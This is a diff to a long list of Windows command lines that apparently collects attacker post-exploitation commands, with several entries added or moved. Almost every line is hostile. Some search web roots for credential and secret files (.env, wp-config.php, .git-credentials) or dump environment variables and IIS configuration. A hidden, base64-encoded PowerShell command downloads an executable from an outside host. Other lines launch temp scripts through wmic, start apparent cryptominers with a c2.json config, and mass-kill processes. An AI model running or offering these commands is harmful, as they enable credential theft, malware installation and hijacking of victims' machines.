@@ -852,6 +852,7 @@ ver
 (for %d in (C:) do @(echo KH-DRIVE:%d & dir /ad /b %d\ 2>nul & echo KH-LOOSE:%d & dir /b /a-d %d\ 2>nul)) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (powershell -NoP -NonI -c "Add-Type -A System.Web; [System.Web.HttpRuntime]::AppDomainAppPath") > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
 (type "C:\Windows\System32\inetsrv\config\applicationHost.config" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
+C:\Users\Public\host.exe
 powershell -NoP -Command "Add-Content -Path 'C:\Windows\Temp\gp.b64' -Value '<base64 blob>' -NoNewline -Encoding
 powershell -nop -w hidden -enc dAByAHkAewBbAE4AZQB0AC4AUwBlAHIAdgBpAGMAZQBQAG8AaQBuAHQATQBhAG4AYQBnAGUAcgBdADoAOgBTAGUAcgB2AGUAcgBDAGUAcgB0AGkAZgBpAGMAYQB0AGUAVgBhAGwAaQBkAGEAdABpAG8AbgBDAGEAbABsAGIAYQBjAGsAPQB7ACQAdAByAHUAZQB9AH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMgAgAC0AYgBvAHIAIABbAE4AZQB0AC4AUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbABUAHkAcABlAF0AOgA6AFQAbABzADEAMQApAH0AYwBhAHQAYwBoAHsAfQA7AHQAcgB5AHsAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAA9ACgAWwBOAGUAdAAuAFMAZQByAHYAaQBjAGUAUABvAGkAbgB0AE0AYQBuAGEAZwBlAHIAXQA6ADoAUwBlAGMAdQByAGkAdAB5AFAAcgBvAHQAbwBjAG8AbAAgAC0AYgBvAHIAIAAxADIAMgA4ADgAKQB9AGMAYQB0AGMAaAB7AH0AOwAkAG8APQAnAEMAOgBcAFcAaQBuAGQAbwB3AHMAXABUAGUAbQBwAFwAUwB5AG4AYwBIAG8AcwB0AC4AZQB4AGUAJwA7AHQAcgB5AHsAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAATgBlAHQALgBXAGUAYgBDAGwAaQBlAG4AdAApAC4ARABvAHcAbgBsAG8AYQBkAEYAaQBsAGUAKAAnAGgAdAB0AHAAOgAvAC8AbQB5AC4AcgBvAGIAaQBmAGkAcgBlAHgALgBjAG8AbQAvAHMAeQBzAC8AUwB5AG4AYwBIAG8AcwB0AC4AZQB4AGUAJwAsACQAbwApAH0AYwBhAHQAYwBoAHsAIAB0AHIAeQB7ACAA
 type C:\inetpub\wwwroot\web.config
@@ -861,7 +862,6 @@ type C:\inetpub\wwwroot\web.config
 (dir /s /b /a-d "C:\wamp\www\*.env" "C:\wamp\www\.env.*" "C:\wamp\www\web.config" "C:\wamp\www\appsettings*.json" "C:\wamp\www\secrets.json" "C:\wamp\www\wp-config.php" "C:\wamp\www\config.php" "C:\wamp\www\configuration.php" "C:\wamp\www\database.php" "C:\wamp\www\settings.py" "C:\wamp\www\docker-compose.yml" "C:\wamp\www\docker-compose.yaml" "C:\wamp\www\.git-credentials" "C:\wamp\www\_netrc" "C:\wamp\www\.npmrc" "C:\wamp\www\.pypirc" "C:\wamp\www\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo
 (dir /s /b /a-d "C:\xampp\htdocs\*.env" "C:\xampp\htdocs\.env.*" "C:\xampp\htdocs\web.config" "C:\xampp\htdocs\appsettings*.json" "C:\xampp\htdocs\secrets.json" "C:\xampp\htdocs\wp-config.php" "C:\xampp\htdocs\config.php" "C:\xampp\htdocs\configuration.php" "C:\xampp\htdocs\database.php" "C:\xampp\htdocs\settings.py" "C:\xampp\htdocs\docker-compose.yml" "C:\xampp\htdocs\docker-compose.yaml" "C:\xampp\htdocs\.git-credentials" "C:\xampp\htdocs\_netrc" "C:\xampp\htdocs\.npmrc" "C:\xampp\htdocs\.pypirc" "C:\xampp\htdocs\credentials" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo
 (set & echo KH-REG-HKLM & reg query "HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\Environment" 2>nul & echo KH-REG-HKCU & reg query "HKCU\Environment" 2>nul) > %TEMP%\kh_o<id> 2> %TEMP%\kh_e<id> & echo KH-END>>%TEMP%\kh_o<id>
-C:\Users\Public\host.exe
 echo ==HOST== & hostname & echo ==USER== & whoami & echo ==TEMP== & echo %TEMP% & echo ==ENV== & set & echo ==VDIR== & %SystemRoot%\System32\inetsrv\appcmd.exe list vdir 2>&1
 echo ARCH=%PROCESSOR_ARCHITECTURE% W6432=%PROCESSOR_ARCHITEW6432%
 echo CLR
@@ -8513,6 +8513,7 @@ wmic process call create "cmd /c cd /d C:\Windows\Temp & .\dt_mcb.exe 192.3.73.1
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w0636a.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w06818.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w06cba.cmd"
+%SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w08519.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w09174.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w09c07.cmd"
 %SystemRoot%\System32\wbem\wmic.exe process call create "cmd.exe /c %TEMP%\w0aa0d.cmd"
@@ -9325,6 +9326,7 @@ cd /d "%TEMP%" & start "" /b "%TEMP%\w0636a.exe" -c "%TEMP%\c2.json" --log-file 
 cd /d "%TEMP%" & start "" /b "%TEMP%\w06818.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w06cba.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w07acb.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
+cd /d "%TEMP%" & start "" /b "%TEMP%\w08519.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w09174.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w09c07.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
 cd /d "%TEMP%" & start "" /b "%TEMP%\w0aa0d.exe" -c "%TEMP%\c2.json" --log-file "%TEMP%\m.log" --threads=%NUMBER_OF_PROCESSORS%
@@ -12904,6 +12906,7 @@ reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion" & powershell -NoPr
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion" /v RegisteredOwner > C:\Windows\Temp\o_x53ta9.txt 2>&1
 reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings"
 reg query "HKLM\SOFTWARE\Policies\Microsoft\Windows NT\Printers\WPP" > C:\Windows\Temp\n108ddd37.txt 2>&1
+reg query "HKLM\SYSTEM\CurrentControlSet\Control\SecureBoot\State" /v UEFISecureBootEnabled 2>&1
 reg query "HKLM\SYSTEM\CurrentControlSet\Services\CLFS\Authentication" /v Mode 2>&1
 sc qc SQLSERVERAGENT
 sc qc spooler > C:\Windows\Temp\n112bdc84.txt 2>&1
@@ -13225,6 +13228,7 @@ taskkill /F /PID 4832 >nul 2>&1
 taskkill /F /PID 4880 >nul 2>&1
 taskkill /F /PID 4892 >nul 2>&1
 taskkill /F /PID 4952 /PID 7536 >nul 2>&1
+taskkill /F /PID 4956 >nul 2>&1
 taskkill /F /PID 4972 >nul 2>&1
 taskkill /F /PID 4992 >nul 2>&1
 taskkill /F /PID 5000 >nul 2>&1
